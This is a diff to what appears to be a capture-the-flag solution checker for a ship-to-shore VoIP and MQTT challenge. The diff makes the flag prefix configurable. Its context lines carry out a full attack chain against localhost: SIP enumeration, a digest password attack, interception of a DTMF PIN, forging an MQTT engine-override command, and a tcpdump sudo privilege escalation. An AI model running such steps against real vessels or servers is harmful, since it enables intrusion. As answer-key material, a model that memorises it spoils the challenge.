@@ -20,6 +20,7 @@ PORT=2220
 HOST="ctfbuilder@127.0.0.1"
 SSH_OPTS=(-i "$KEY" -p "$PORT" -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile=/dev/null -o ConnectTimeout=10)
 RELEASE_SECRET=$(cat ../organizer/release-secret.txt)
+FLAG_PREFIX="${FLAG_PREFIX:-HLC}"
 
 SSH() { ssh "${SSH_OPTS[@]}" "$HOST" "$@"; }
 SCP() { scp -i "$KEY" -P "$PORT" -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile=/dev/null "$@"; }
@@ -30,7 +31,7 @@ check() {
     want=$(python3 -c "
 import hmac, hashlib
 d = hmac.new('$RELEASE_SECRET'.encode(), f'fathomline-legendary-shiptoshore:$n'.encode(), hashlib.sha256).hexdigest()
-print(f'HLC{{{d[:10]}}}')")
+print(f'$FLAG_PREFIX{{{d[:10]}}}')")
     if [ "$got" = "$want" ]; then
         echo "flag $n: OK ($got)"
     else
@@ -46,13 +47,13 @@ SCP scripts/sip_verify_tool.py ../docker/wordlist-shiptoshore.txt "$HOST:/tmp/"
 echo "== Flag 1: SIP OPTIONS banner grab (svmap-style) =="
 BANNER=$(SSH "python3 /tmp/sip_verify_tool.py banner 127.0.0.1 5060")
 echo "banner: $BANNER"
-F1=$(echo "$BANNER" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F1=$(echo "$BANNER" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 1 "$F1"
 
 echo "== Flag 2: REGISTER extension enumeration realm leak (svwar-style) =="
 REALM=$(SSH "python3 /tmp/sip_verify_tool.py realm 127.0.0.1 5060 1002")
 echo "realm: $REALM"
-F2=$(echo "$REALM" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F2=$(echo "$REALM" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 2 "$F2"
 
 echo "== Flag 3: real REGISTER digest dictionary attack (svcrack-style) against 1002 =="
@@ -65,7 +66,7 @@ fi
 
 F3=0
 for i in $(seq 1 15); do
-    OUT=$(SSH "mosquitto_sub -h 127.0.0.1 -p 1883 -t fathomline/vessel/4471/ops/sip-alert -C 1 -W 2" 2>/dev/null | grep -oE 'HLC\{[a-f0-9]{10}\}' || true)
+    OUT=$(SSH "mosquitto_sub -h 127.0.0.1 -p 1883 -t fathomline/vessel/4471/ops/sip-alert -C 1 -W 2" 2>/dev/null | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" || true)
     if [ -n "$OUT" ]; then F3="$OUT"; break; fi
 done
 check 3 "$F3"
@@ -74,7 +75,7 @@ echo "== Flags 4-5: real inbound call (scheduled shore-dispatch job), real RTP, 
 echo "   (waiting up to ~75s for the scheduled dispatch call to reach our registered softphone)"
 CALL_OUT=$(SSH "python3 /tmp/sip_verify_tool.py listen-call 127.0.0.1 5060 1002 fathom2024 127.0.0.1 75")
 echo "$CALL_OUT"
-F4=$(echo "$CALL_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F4=$(echo "$CALL_OUT" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 4 "$F4"
 PIN=$(echo "$CALL_OUT" | grep '^DTMF=' | cut -d= -f2)
 echo "decoded DTMF PIN: $PIN"
@@ -85,21 +86,21 @@ fi
 
 F5=0
 for i in $(seq 1 15); do
-    OUT=$(SSH "mosquitto_sub -h 127.0.0.1 -p 1883 -t fathomline/vessel/4471/ops/dtmf-alert -C 1 -W 2" 2>/dev/null | grep -oE 'HLC\{[a-f0-9]{10}\}' || true)
+    OUT=$(SSH "mosquitto_sub -h 127.0.0.1 -p 1883 -t fathomline/vessel/4471/ops/dtmf-alert -C 1 -W 2" 2>/dev/null | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" || true)
     if [ -n "$OUT" ]; then F5="$OUT"; break; fi
 done
 check 5 "$F5"
 
 echo "== Flag 6: no-ACL MQTT broker -- retained recon leak =="
 F6_RAW=$(SSH "mosquitto_sub -h 127.0.0.1 -p 1883 -t fathomline/vessel/4471/ops/notice -C 1 -W 5")
-F6=$(echo "$F6_RAW" | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F6=$(echo "$F6_RAW" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 6 "$F6"
 
 echo "== Flag 7: forging an 'authorized' engine-override command with the decoded PIN =="
 SSH "mosquitto_pub -h 127.0.0.1 -p 1883 -t fathomline/vessel/4471/engine/override -m '{\"cmd\":\"override_release\",\"pin\":\"${PIN}\"}'"
 F7=0
 for i in $(seq 1 15); do
-    OUT=$(SSH "mosquitto_sub -h 127.0.0.1 -p 1883 -t fathomline/vessel/4471/ops/ack -C 1 -W 2" 2>/dev/null | grep -oE 'HLC\{[a-f0-9]{10}\}' || true)
+    OUT=$(SSH "mosquitto_sub -h 127.0.0.1 -p 1883 -t fathomline/vessel/4471/ops/ack -C 1 -W 2" 2>/dev/null | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" || true)
     if [ -n "$OUT" ]; then F7="$OUT"; break; fi
 done
 check 7 "$F7"
@@ -115,9 +116,9 @@ if [ -z "$SESSION_OUT" ]; then
     cat /tmp/sts-verify-session.err >&2 || true
     exit 1
 fi
-F8=$(echo "$SESSION_OUT" | sed -n '/FLAG8START/,/FLAG9START/p' | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F8=$(echo "$SESSION_OUT" | sed -n '/FLAG8START/,/FLAG9START/p' | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 8 "$F8"
-F9=$(echo "$SESSION_OUT" | sed -n '/FLAG9START/,$p' | grep -oE 'HLC\{[a-f0-9]{10}\}')
+F9=$(echo "$SESSION_OUT" | sed -n '/FLAG9START/,$p' | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}")
 check 9 "$F9"
 
 echo "== Flag 10: real 'tcpdump' GTFOBins privesc (passwordless sudo) =="
@@ -129,7 +130,7 @@ REMOTE_CMD="echo ${PAYLOAD_B64} | base64 -d > /tmp/sts-gtfo.sh; chmod +x /tmp/st
 ROOT_OUT=$(timeout 25 sshpass -p fathom2024 ssh -p "$PORT" -o StrictHostKeyChecking=accept-new -o UserKnownHostsFile=/dev/null \
     voipops@127.0.0.1 "$REMOTE_CMD")
 echo "$ROOT_OUT"
-F10=$(echo "$ROOT_OUT" | grep -oE 'HLC\{[a-f0-9]{10}\}' | tail -1)
+F10=$(echo "$ROOT_OUT" | grep -oE "${FLAG_PREFIX}\{[a-f0-9]{10}\}" | tail -1)
 check 10 "$F10"
 
 echo "== Confirming voipops genuinely has no broader sudo rights =="
